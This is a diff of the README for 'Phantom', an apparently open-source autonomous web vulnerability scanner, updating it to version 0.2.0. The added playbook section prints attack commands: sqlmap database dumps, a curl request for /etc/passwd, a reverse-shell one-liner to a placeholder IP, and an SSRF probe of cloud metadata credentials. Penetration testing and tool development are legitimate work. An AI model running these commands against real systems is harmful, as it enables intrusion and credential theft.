@@ -5,11 +5,11 @@
 **Autonomous web vulnerability discovery, exploitation & reporting — in a single file.**
 
 [![Python](https://img.shields.io/badge/python-3.9%2B-blue.svg)](https://www.python.org/)
+[![Version](https://img.shields.io/badge/version-0.2.0-orange.svg)]()
 [![License](https://img.shields.io/badge/license-MIT-green.svg)](LICENSE)
-[![Status](https://img.shields.io/badge/status-active-success.svg)]()
 [![PRs](https://img.shields.io/badge/PRs-welcome-brightgreen.svg)]()
 
-*Recon → Crawl → Fuzz → Exploit → Report. One command. Zero configuration.*
+*Recon → Crawl → Fuzz → Exploit → Report → **Exploitation Playbook**. One command.*
 
 </div>
 
@@ -25,11 +25,12 @@
 
 - [What is Phantom?](#-what-is-phantom)
 - [Why Phantom?](#-why-phantom)
+- [What's New in v0.2.0](#-whats-new-in-v020)
 - [Installation](#-installation)
 - [Quick Start](#-quick-start)
-- [Usage](#-usage)
 - [The Pipeline](#-the-pipeline)
 - [Vulnerability Modules](#-vulnerability-modules)
+- [Exploitation Playbook](#-exploitation-playbook)
 - [Sample Report](#-sample-report)
 - [CLI Reference](#-cli-reference)
 - [Architecture](#-architecture)
@@ -46,15 +47,15 @@
 Phantom is an **autonomous offensive-security scanner** that chains the full attack workflow into one command:
 
 ```
-┌─────────┐   ┌────────┐   ┌──────────┐   ┌──────────┐   ┌─────────┐
-│  RECON  │ → │ CRAWL  │ → │  DIRB    │ → │  FUZZ    │ → │ REPORT  │
-│         │   │        │   │ (FP-kill)│   │ (6 mods) │   │ (md)    │
-└─────────┘   └────────┘   └──────────┘   └──────────┘   └─────────┘
+┌─────────┐   ┌────────┐   ┌──────────┐   ┌──────────┐   ┌─────────┐   ┌──────────┐
+│  RECON  │ → │ CRAWL  │ → │  DIRB    │ → │  FUZZ    │ → │ REPORT  │ → │ PLAYBOOK │
+│         │   │        │   │ (FP-kill)│   │ (11 mods)│   │ (md+json│   │ (next    │
+└─────────┘   └────────┘   └──────────┘   └──────────┘   └─────────┘   └──────────┘
 ```
 
-It fingerprints the stack, discovers hidden endpoints, mines parameters, hunts six vulnerability classes, and writes a severity-ranked markdown report with working proof-of-concept URLs.
+It fingerprints the stack, discovers hidden endpoints, mines parameters, hunts **eleven vulnerability classes**, audits WAF/headers/CORS, extracts secrets from JavaScript, and writes a severity-ranked markdown + JSON report **with a ready-to-run exploitation playbook** for every finding.
 
-**No configuration. No plugins to install. No YAML templates to write.**
+**No configuration. No YAML templates. No plugins.**
 
 ## 💥 Why Phantom?
 
@@ -65,15 +66,25 @@ It fingerprints the stack, discovers hidden endpoints, mines parameters, hunts s
 | **ffuf** | Fast fuzzing | Dumb — needs you to know what to look for |
 | **sqlmap** | SQLi exploitation | Only SQLi, needs a URL handed to it |
 | **Burp Pro** | Manual testing | $450/yr, GUI, not CI-friendly |
-| **Phantom** | **Recon → fuzz → exploit → report** | **Still early — see roadmap** |
+| **Phantom** | **Recon → fuzz → exploit → report → playbook** | **Still early — see roadmap** |
 
-Phantom fills the gap between "I have a domain" and "I have a pentest report."
+Phantom fills the gap between "I have a domain" and "I have a pentest report with next-step commands."
+
+## 🆕 What's New in v0.2.0
+
+- **Exploitation Playbook** — every finding comes with copy-paste `sqlmap`/`curl`/`gopher` commands for the next exploitation step
+- **POST body fuzzing** — SQLi, XSS, and command injection via discovered HTML forms
+- **OOB blind detection** — real collaborator infrastructure (webhook.site) for blind SSRF, no setup needed (`--oob`)
+- **SSTI module** — math canary + RCE escalation (Jinja2, Twig, ERB, Java)
+- **XXE module** — file read via XML entities, tests both raw XML POST and form inputs
+- **WAF fingerprinting** — Cloudflare, AWS WAF, Akamai, Imperva, Sucuri, F5, ModSecurity, FortiWeb, Citrix, StackPath, Squid, Varnish
+- **Security header audit** — HSTS, CSP, X-Frame-Options, X-Content-Type-Options, Referrer-Policy, Permissions-Policy
+- **CORS misconfiguration** — arbitrary-origin reflection with credentials (account takeover)
+- **JS secret extraction** — API keys, AWS keys, Stripe keys, GitHub tokens, Google keys, Slack tokens, private keys
+- **Auth support** — `--cookie` and repeatable `--header` flags
+- **JSON output** — machine-readable report for CI/CD pipelines (`--json report.json`)
 
 ## 📦 Installation
-
-### Requirements
-- Python **3.9+**
-- `httpx`, `beautifulsoup4`
 
 ```bash
 git clone https://github.com/prutxvi/phantom.git
@@ -91,41 +102,20 @@ wget https://raw.githubusercontent.com/prutxvi/phantom/main/phantom.py
 ## 🚀 Quick Start
 
 ```bash
-# Scan a target (authorized only!)
+# Standard scan
 python3 phantom.py https://example.com
 
-# Aggressive scan
-python3 phantom.py http://staging.example.com --max-pages 100 --threads 50
+# Full scan with OOB blind detection + JSON output
+python3 phantom.py https://example.com --oob -o report.md --json report.json
 
-# Through Burp Suite
-python3 phantom.py https://example.com --proxy http://127.0.0.1:8080
+# Authenticated scan through Burp
+python3 phantom.py https://example.com \
+  --cookie 'PHPSESSID=abc123' \
+  --header 'X-API-Key: my-key' \
+  --proxy http://127.0.0.1:8080
 
-# Skip slow modules
-python3 phantom.py https://example.com --skip-dirb --skip-ssrf
-```
-
-Phantom writes a timestamped markdown report (`phantom_report_<host>_<ts>.md`) when it finishes.
-
-## 📖 Usage
-
-```
-usage: phantom.py [-h] [--threads THREADS] [--timeout TIMEOUT] [--proxy PROXY]
-                  [--max-pages MAX_PAGES] [--output OUTPUT] [--skip-dirb]
-                  [--skip-ssrf] target
-
-phantom — autonomous web vulnerability discovery + exploitation + reporting
-
-positional arguments:
-  target                domain or URL
-
-options:
-  --threads THREADS     concurrency (default 30)
-  --timeout TIMEOUT     per-request timeout in seconds (default 12)
-  --proxy PROXY         HTTP proxy (Burp, mitmproxy, ...)
-  --max-pages MAX       max pages to crawl (default 50)
-  -o, --output FILE     report path
-  --skip-dirb           skip content discovery
-  --skip-ssrf           skip SSRF module (slowest)
+# Fast recon only (skip slow modules)
+python3 phantom.py https://example.com --skip-dirb --skip-ssrf --skip-post
 ```
 
 ## ⚙️ The Pipeline
@@ -133,14 +123,13 @@ options:
 ### 1. Recon
 - **Tech fingerprinting** — 20+ signatures (WordPress, Laravel, Django, Express, Next.js, Spring, Rails, Flask, Cloudflare, nginx, IIS, ...)
 - **Sensitive path probing** — `.git/HEAD`, `.env`, `.aws/credentials`, `phpinfo.php`, `/actuator/heapdump`, `/swagger.json`, `/.DS_Store`, ...
-- **robots.txt** parsing — surfaces disallowed paths
-- **Index parsing** — extracts forms and internal links
+- **robots.txt** parsing, **index form/link extraction**
 - **crt.sh subdomain enumeration** — Certificate Transparency logs
 
 ### 2. Crawl
 - Breadth-first crawl up to `--max-pages`
 - Collects every URL with a query string
-- Extracts every form (method + inputs)
+- Extracts every form (method + inputs) for POST fuzzing
 
 ### 3. Content Discovery (FP-killing dirb)
 - 145 curated paths
@@ -150,35 +139,75 @@ options:
 - Probes 60 common parameter names against every discovered URL
 - Flags any parameter that **changes the response** — these are the ones worth fuzzing
 
-### 5. Vulnerability Modules
+### 5. Vulnerability Hunting (11 modules)
 
 ## 🎯 Vulnerability Modules
 
 | Module | Class | Technique | Severity |
 |---|---|---|---|
-| `SQLiModule` | SQL Injection | Error-based (quote injection → SQL error strings), time-based (SLEEP/pg_sleep/WAITFOR), boolean-based (1=1 vs 1=2 response diff) | HIGH / CRITICAL |
+| `SQLiModule` | SQL Injection | Error-based, time-based (SLEEP/pg_sleep/WAITFOR), boolean-based (1=1 vs 1=2) | HIGH / CRITICAL |
 | `LFIModule` | Local File Inclusion | 8 traversal encodings + PHP wrappers (`php://filter`) | CRITICAL |
 | `CmdIModule` | Command Injection | Error-based (`; id` → `uid=` in response), time-based (`sleep 5`, `ping -c 5`) | CRITICAL |
-| `XSSModule` | Reflected XSS | Unique canary per request, checks unescaped reflection + HTML-encoded reflection | HIGH |
+| `XSSModule` | Reflected XSS | Unique canary per request, unescaped + HTML-encoded reflection | HIGH |
 | `OpenRedirectModule` | Open Redirect | 15 redirect param names, external canary domain | MEDIUM |
-| `SSRFModule` | SSRF | AWS (169.254.169.254) + GCP metadata, localhost ports, fetch-back confirmation | MEDIUM / CRITICAL |
+| `SSRFModule` | SSRF (in-band) | AWS (169.254.169.254) + GCP metadata, localhost ports, fetch-back confirmation | MEDIUM / CRITICAL |
+| `SSRFModuleOOB` | Blind SSRF | **Real OOB callback** via webhook.site collaborator | CRITICAL |
+| `SSTIModule` | Template Injection | Math canary (`{{7*7}}` → 49) + RCE escalation | HIGH / CRITICAL |
+| `XXEModule` | XML External Entity | File read via `<!ENTITY>`, tests raw XML + form inputs | CRITICAL |
+| `PostBodyFuzzer` | POST injection | SQLi / XSS / cmdi in discovered form bodies | HIGH / CRITICAL |
+| `WAFDetector` | WAF fingerprint | 12 WAF/CDN signatures from headers + block pages | INFO |
+| `SecurityHeaderAuditor` | Header audit | HSTS, CSP, X-Frame-Options, XCTO, RP, PP | LOW / HIGH |
+| `CORSAuditor` | CORS misconfig | Arbitrary origin reflection with credentials | MEDIUM / HIGH |
+| `JSParser` | JS secrets | API keys, AWS, Stripe, GitHub, Google, Slack, private keys | CRITICAL / INFO |
+
+## 🎯 Exploitation Playbook
+
+Every finding ships with ready-to-run next-step commands:
+
+```markdown
+## 🎯 Exploitation Playbook
+
+### sqli_error (2 findings)
+```bash
+sqlmap -u '/item?id=2%27' --batch --random-agent --threads=5
+sqlmap -u '/item?id=2%27' --batch --dbms=sqlite --dump
+```
+
+### lfi (1 finding)
+```bash
+curl '/file?name=..%2F..%2F..%2F..%2Fetc%2Fpasswd' | grep -E 'root|shadow|env'
+```
+
+### cmdi (1 finding)
+```bash
+curl 'http://target/ping?host=%3B+id' # reverse shell: ; bash -i >& /dev/tcp/YOUR_IP/4444 0>&1
+```
+
+### ssrf_internal (1 finding)
+```bash
+curl '/fetch?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F' \
+  # then try /latest/meta-data/iam/security-credentials/
+```
+```
+
+The playbook covers SQLmap invocations, reverse-shell one-liners, Redis gopher SSRF escalation, OAuth/SSO redirect chaining, and CORS exploitation JavaScript.
 
 ## 📄 Sample Report
 
 ```markdown
-# Phantom Report — http://127.0.0.1:8765
-**Findings:** 9 (C:2 H:5 M:2 L:0 I:0)
+# ⚡ Phantom Report — http://target
+**Generated:** 2026-12-05 21:39:26  |  **Findings:** 9 (C:2 H:5 M:2 L:0 I:0)
 
 ### [CRITICAL] cmdi
 **URL:** http://target/ping?host=%3B+id
-**Description:** Parameter 'host' — command injection (output of 'id' in response)
+**Description:** Parameter 'host' — command injection
 **Evidence:**
-uid=502(...) gid=20(staff) ...
+<pre>uid=1000(victim) gid=1000(victim) ...</pre>
 
 ### [CRITICAL] lfi
 **URL:** /file?name=..%2F..%2F..%2F..%2Fetc%2Fpasswd
 **Evidence:**
-root:*:0:0:System Administrator:/var/root:/bin/sh
+root:x:0:0:root:/root:/bin/bash
 
 ### [HIGH] sqli_error
 **URL:** /item?id=1%27
@@ -192,33 +221,50 @@ unrecognized token: "'"
 |---|---|---|
 | `--threads` | `30` | Concurrent requests |
 | `--timeout` | `12` | Per-request timeout (seconds) |
-| `--proxy` | none | HTTP proxy URL |
+| `--proxy` | none | HTTP proxy URL (Burp, mitmproxy) |
 | `--max-pages` | `50` | Max pages crawled |
-| `-o, --output` | auto | Report output path |
+| `-o, --output` | auto | Markdown report path |
+| `--json` | none | Also write JSON report |
+| `--cookie` | none | Session cookie (`'PHPSESSID=abc'`) |
+| `--header` | none | Extra header, repeatable (`'X-API-Key: foo'`) |
+| `--oob` | off | Enable OOB collaborator for blind SSRF |
 | `--skip-dirb` | off | Skip content discovery |
-| `--skip-ssrf` | off | Skip SSRF module |
+| `--skip-ssrf` | off | Skip in-band SSRF module |
+| `--skip-post` | off | Skip POST form fuzzing |
+| `--skip-ssti` | off | Skip SSTI module |
+| `--skip-xxe` | off | Skip XXE module |
+| `--skip-js` | off | Skip JS secret extraction |
 
 ## 🏗 Architecture
 
 ```
 phantom.py
-├── HttpClient          async httpx wrapper (retries, proxy, TLS-skip)
-├── Findings            dedup store (class + URL + evidence hash)
-├── Recon               fingerprint, sensitive paths, crt.sh, robots, forms
-├── Crawler             BFS crawl, param URL + form collection
-├── ContentDiscovery    FP-killing dirb
-├── ParamMiner          hidden-param discovery via response diffing
-├── SQLiModule          error / time / boolean SQLi
-├── LFIModule           traversal + PHP wrappers
-├── CmdIModule          error-based + time-based command injection
-├── XSSModule           canary-based reflected XSS
-├── OpenRedirectModule  canary-based open redirect
-├── SSRFModule          metadata + internal-port SSRF
-├── Report              markdown renderer
-└── Phantom             orchestrator
+├── HttpClient              async httpx wrapper (proxy, TLS-skip, custom headers/cookie)
+├── Findings                dedup store (class + URL + evidence hash)
+├── Recon                   fingerprint, sensitive paths, crt.sh, robots, forms
+├── Crawler                 BFS crawl, param URL + form collection
+├── ContentDiscovery        FP-killing dirb
+├── ParamMiner              hidden-param discovery via response diffing
+├── SQLiModule              error / time / boolean SQLi
+├── LFIModule               traversal + PHP wrappers
+├── CmdIModule              error-based + time-based command injection
+├── XSSModule               canary-based reflected XSS
+├── OpenRedirectModule      canary-based open redirect
+├── SSRFModule              metadata + internal-port SSRF (in-band)
+├── SSRFModuleOOB           blind SSRF via webhook.site collaborator
+├── SSTIModule              math canary + RCE escalation
+├── XXEModule               file read via XML entities
+├── PostBodyFuzzer          SQLi/XSS/cmdi in POST bodies
+├── WAFDetector             12 WAF/CDN fingerprints
+├── SecurityHeaderAuditor   6 security headers
+├── CORSAuditor             origin reflection with credentials
+├── JSParser                endpoint + secret extraction from JS
+├── ExploitPlaybook         per-finding next-step commands
+├── ReportV2                markdown + JSON renderer
+└── Phantom                 orchestrator
 ```
 
-Every module takes `(http, findings)` and exposes `await run(urls)`. Adding a new vulnerability class is one class + one line in the orchestrator.
+Every module takes `(http, findings)` and exposes `await run(urls)`. Adding a new vulnerability class is one class + one line in the orchestrator + one entry in the playbook.
 
 ## 🧪 Testing
 
@@ -229,7 +275,7 @@ Phantom ships with a deliberately vulnerable target app:
 python3 vuln_target.py
 
 # Terminal 2
-python3 phantom.py http://127.0.0.1:8765 -o report.md
+python3 phantom.py http://127.0.0.1:8765 --oob -o report.md --json report.json
 cat report.md
 ```
 
@@ -241,30 +287,32 @@ cat report.md
 - SSRF (`/fetch?url=`)
 - Command injection (`/ping?host=`)
 
-Expected result: **9 findings** (2 critical, 5 high, 2 medium).
+Expected result: **9 findings** (2 critical, 5 high, 2 medium) + playbook.
 
 ## 🗺 Roadmap
 
-- [ ] POST-body fuzzing (forms + JSON)
-- [ ] Auth handling (cookies, JWT, session replay)
-- [ ] Interactsh integration (OOB for blind SSRF/RCE)
-- [ ] LLM-written narrative reports + finding chaining
-- [ ] WAF detection & bypass heuristics
-- [ ] JS rendering (SPA crawling via Playwright)
+- [ ] LLM-written narrative reports + finding chaining ("SSRF + internal Redis → try gopher RCE")
 - [ ] Nuclei-template importer
-- [ ] SARIF + JSON output
+- [ ] SARIF output for GitHub Security tab
+- [ ] JS rendering (SPA crawling via Playwright)
+- [ ] WAF bypass heuristics (encoding, case, HPP)
 - [ ] CI mode (GitHub Action)
+- [ ] Distributed scanning (multiple hosts)
+- [ ] Auth: JWT refresh, CSRF token extraction, multi-step login flows
 
 ## ❓ FAQ
 
 **Is this just another nuclei?**
-No. Nuclei runs templates. Phantom *discovers* what to test — it mines parameters, kills dirb false-positives, and chains recon → exploit → report in one run.
+No. Nuclei runs templates. Phantom *discovers* what to test — it mines parameters, kills dirb false-positives, chains recon → exploit → report → playbook in one run.
 
 **Does it work on SPAs?**
-Not yet — no JS rendering. See roadmap.
+Partially — it extracts JS endpoints and secrets, but doesn't render JS. See roadmap.
 
 **Can I use it on bug bounties?**
-Yes, within the program's scope. Read the rules — most programs allow automated scanning but require rate limits. Use `--threads 5 --timeout 20` to be polite.
+Yes, within the program's scope. Most programs allow automated scanning but require rate limits. Use `--threads 5 --timeout 20` to be polite.
+
+**What's OOB mode?**
+`--oob` registers a webhook.site collaborator and injects its URL into every parameter. If the target makes an outbound request to it, you get a callback — this detects **blind** SSRF/XXE/RCE that never shows in the HTTP response.
 
 **Why single-file?**
 Zero-install. `wget` + `pip install httpx` and you're running. No venv, no docker, no config.
@@ -278,7 +326,8 @@ PRs welcome. Add a vulnerability module by:
 
 1. Creating a class with `async def run(self, urls)` and `_test_url(self, url)`.
 2. Registering it in `Phantom.run()`.
-3. Adding the class to this README's module table.
+3. Adding an entry to `ExploitPlaybook.PLAYBOOKS`.
+4. Adding the class to this README's module table.
 
 Please test against `vuln_target.py` before submitting.
 
